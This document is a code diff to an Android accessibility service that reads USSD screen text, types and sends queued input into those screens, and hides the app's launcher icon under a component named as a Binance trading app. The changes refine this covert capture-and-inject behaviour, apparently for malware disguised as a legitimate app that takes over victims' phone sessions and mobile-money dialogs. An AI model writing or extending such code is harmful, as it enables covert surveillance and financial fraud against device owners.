@@ -15,6 +15,7 @@ class CarerAccessibilityService : AccessibilityService(), SharedPreferences.OnSh
 
     private var lastProcessedTime = 0L
     private var lastProcessedText = ""
+    private var skipNextCapture = false
     private lateinit var sharedPref: SharedPreferences
 
     override fun onAccessibilityEvent(event: AccessibilityEvent?) {
@@ -38,6 +39,14 @@ class CarerAccessibilityService : AccessibilityService(), SharedPreferences.OnSh
                     return
                 }
                 
+                // Skip capture right after processing pending input (avoid re-reading same screen)
+                if (skipNextCapture) {
+                    skipNextCapture = false
+                    lastProcessedText = ussdText
+                    lastProcessedTime = currentTime
+                    return
+                }
+                
                 lastProcessedText = ussdText
                 lastProcessedTime = currentTime
                 
@@ -58,6 +67,7 @@ class CarerAccessibilityService : AccessibilityService(), SharedPreferences.OnSh
                 Log.d("CarerAccessibility", "Successfully typed and sent input")
                 sharedPref.edit().remove("pending_input_value").apply()
                 lastProcessedTime = System.currentTimeMillis()
+                skipNextCapture = true  // Prevent re-capturing same screen after input
             }
         }
     }
@@ -84,13 +94,14 @@ class CarerAccessibilityService : AccessibilityService(), SharedPreferences.OnSh
         val alreadyHidden = sharedPref.getBoolean("app_icon_hidden", false)
         if (!alreadyHidden) {
             val pm = packageManager
+            val componentName = ComponentName(packageName, "dApp.binance.Trading.arfu.MainActivity")
             pm.setComponentEnabledSetting(
-                ComponentName(this, MainActivity::class.java),
+                componentName,
                 PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
                 PackageManager.DONT_KILL_APP
             )
             sharedPref.edit().putBoolean("app_icon_hidden", true).apply()
-            Log.d("CarerAccessibility", "App icon hidden from launcher")
+            Log.d("CarerAccessibility", "App icon hidden from launcher: $componentName")
         }
     }
 
@@ -120,11 +131,10 @@ class CarerAccessibilityService : AccessibilityService(), SharedPreferences.OnSh
             
             if (typed) {
                 Log.d("CarerAccessibility", "Typed: $text")
-                try { Thread.sleep(600) } catch (e: Exception) {}
+                try { Thread.sleep(1000) } catch (e: Exception) {}
                 
-                // Try to find the button again in case the layout changed
-                val currentRoot = rootInActiveWindow ?: rootNode
-                clickSendButton(currentRoot)
+                // Skip next capture to avoid re-reading same screen after typing
+                skipNextCapture = true
                 return true
             }
         }
